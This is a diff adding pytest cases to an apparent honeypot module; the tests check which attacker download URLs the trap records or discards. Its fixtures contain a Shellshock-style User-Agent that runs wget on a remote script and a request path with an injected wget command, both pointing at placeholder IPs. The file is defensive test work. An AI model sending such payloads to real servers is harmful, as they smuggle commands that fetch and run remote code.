@@ -24,6 +24,34 @@ def test_find_urls_from_exploit():
     assert "91.9.9.9:8080/m.sh" in urls
 
 
+def test_not_payload_own_address_or_scanner_info(tmp_path):
+    trap = hp.Trap(tmp_path)
+    trap.home_names = ("home.example.org",)
+    h = [("User-Agent", "Mozilla/5.0 Chrome/49"), ("Referer", "https://122.1.1.1:9443/"), ("Origin", "https://home.example.org:9443")]
+    assert "urls" not in trap.record("5.5.5.5", "GET", "/favicon.ico", "", h, b"", "", "slow", "122.1.1.1")
+    h2 = [("User-Agent", "Hello from Scanner, see https://docs.scanner.example/info")]
+    assert "urls" not in trap.record("5.5.5.6", "GET", "/", "", h2, b"", "", "login", "122.1.1.1")
+    # 攻擊放在 User-Agent 的 wget 還是要抓（Shellshock 那種）
+    h3 = [("User-Agent", "() { :; }; /bin/bash -c 'wget http://45.1.2.3/x.sh'")]
+    assert trap.record("5.5.5.7", "GET", "/cgi-bin/x", "", h3, b"", "", "slow", "122.1.1.1")["urls"] == ["http://45.1.2.3/x.sh"]
+
+
+def test_reclean_old_false_urls(tmp_path):
+    import json
+
+    (tmp_path / "honeypot.json").write_text(json.dumps({"events": [
+        {"t": 1, "ip": "9.9.9.9", "fp": "a", "to": "122.1.1.1", "path": "/", "urls": ["https://122.1.1.1:9443"]},
+        {"t": 2, "ip": "9.9.9.8", "fp": "b", "to": "122.1.1.1", "m": "POST", "path": "/", "urls": ["https://docs.scanner.example/r/1", "http://45.1.2.3/x"]},
+        {"t": 3, "ip": "9.9.9.7", "fp": "a", "to": "122.1.1.1", "m": "GET", "path": "/cgi-bin/;wget http://45.9.9.9/a", "urls": ["http://45.9.9.9/a"]},
+    ], "groups": {"a": {"ua": "x", "urls": 1}, "b": {"ua": "hello see https://docs.scanner.example/r", "urls": 2}}}))
+    trap = hp.Trap(tmp_path)
+    assert trap.false_urls == ["https://122.1.1.1:9443", "https://docs.scanner.example/r/1"]
+    assert "urls" not in trap.events[0] and trap.events[0]["urls_false"] == ["https://122.1.1.1:9443"]
+    assert trap.events[1]["urls"] == ["http://45.1.2.3/x"] and trap.groups["b"]["urls"] == 1
+    assert trap.events[2]["urls"] == ["http://45.9.9.9/a"]  # 網址裡的是真的
+    assert hp.Trap(tmp_path).false_urls == []  # 只做一次
+
+
 def test_record_creds_canary_and_groups(tmp_path):
     t = [1000.0]
     trap = hp.Trap(tmp_path, clock=lambda: t[0])
